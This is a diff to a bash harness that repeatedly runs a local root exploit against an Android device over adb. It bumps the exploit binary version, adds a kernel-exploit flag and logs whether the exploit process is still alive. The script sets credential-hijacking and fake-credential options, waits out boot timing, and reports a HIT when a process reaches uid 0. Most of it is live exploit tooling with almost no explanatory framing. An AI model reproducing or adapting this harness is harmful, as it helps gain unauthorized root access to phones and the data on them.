@@ -4,10 +4,10 @@
 cd "$(dirname "$0")/../.." || exit 1
 MAX=${1:-200}; DEV=192.168.31.142:5555
 MINUP=${MINUP:-70}   # ★A611b: 三星经验——开机 <120s 时写窗口关闭(ret=0)，必须等够 boot quiet window
-BIN=tmp/root/bin/glf.p144; EXP=a38494be1b1a22eabd3e704dd3ea31d8
+BIN=tmp/root/bin/glf.p145; EXP=9258c6a32b6b266a6d28a7dff0f59a2e
 LOG=tmp/root/credhack_attempts.log
 BASE="$(grep -oP 'ENVS="\K[^"]+' tmp/root/stage7.sh | tr ' ' '\n' | grep -vE '^G12_(T2_DELAY|CREDHIJACK|OWNER_TASK|LM_WAITER)' | tr '\n' ' ')"
-E="$BASE G12_T2_DELAY=500 G12_FAKE_CRED_LOW=1 G12_TGT_REL=0x8b8 G12_LM_FAKE2=1 G12_TREE_ROOT=1 G12_TASK_FROM_CUR=1 G12_MMAP_EV=1"
+E="$BASE G12_T2_DELAY=500 G12_FAKE_CRED_LOW=1 G12_TGT_REL=0x8b8 G12_LM_FAKE2=1 G12_TREE_ROOT=1 G12_TASK_FROM_CUR=1 G12_MMAP_EV=1 G12_FV_LONG=1"
 wait_dev() { local i U; for i in $(seq 1 60); do adb connect $DEV >/dev/null 2>&1
   U=$(timeout 6 adb -s $DEV shell 'cut -d. -f1 /proc/uptime' 2>/dev/null|tr -d '\r')
   [ -n "$U" ] && [ "$U" -gt ${MINUP:-130} ] 2>/dev/null && { echo "up=$U"; return 0; }; sleep 15; done; return 1; }
@@ -27,6 +27,7 @@ for A in $(seq 1 $MAX); do
     UU=$(timeout 6 adb -s $DEV shell "grep -E '^Uid' /proc/$P/status" 2>/dev/null|tr -d '\r')
     case "$UU" in *"0	0	0	0"*) echo "★★★ HIT $UU" | tee -a $LOG; HIT=1; break;; esac
   done
+  echo "alive=$(timeout 6 adb -s $DEV shell 'pidof glfZ 2>/dev/null' 2>/dev/null|tr -d '\r')" >> $LOG   # glfZ-alive-check
   echo "ev=$(timeout 8 adb -s $DEV shell 'od -A n -t x4 /data/local/tmp/gl_ev.bin 2>/dev/null|head -2|tr -s " "' 2>/dev/null|tr -d '\r'|tr '\n' ' ')" >> $LOG
   # ★A643: 显式抓判据行（tail -3 会截掉 selfcomm/maincomm）
 
